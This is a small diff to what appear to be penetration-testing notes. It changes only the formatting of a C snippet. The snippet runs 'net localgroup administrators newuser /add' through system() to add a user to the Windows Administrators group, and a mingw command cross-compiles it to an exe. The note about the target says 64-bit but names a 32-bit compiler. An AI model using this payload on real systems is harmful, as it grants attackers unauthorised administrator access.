@@ -26,7 +26,7 @@ Compile to exe
 * `int i;`
 * `i=system ("net localgroup administrators newuser /add");`
 * `return 0;`
-`}`
+* `}`
 
 Compile to exe
 * Windows 64-bit target: root@kali:~# i686-w64-mingw32-gcc -o addusertoAdmin.exe addusertoAdmin.c
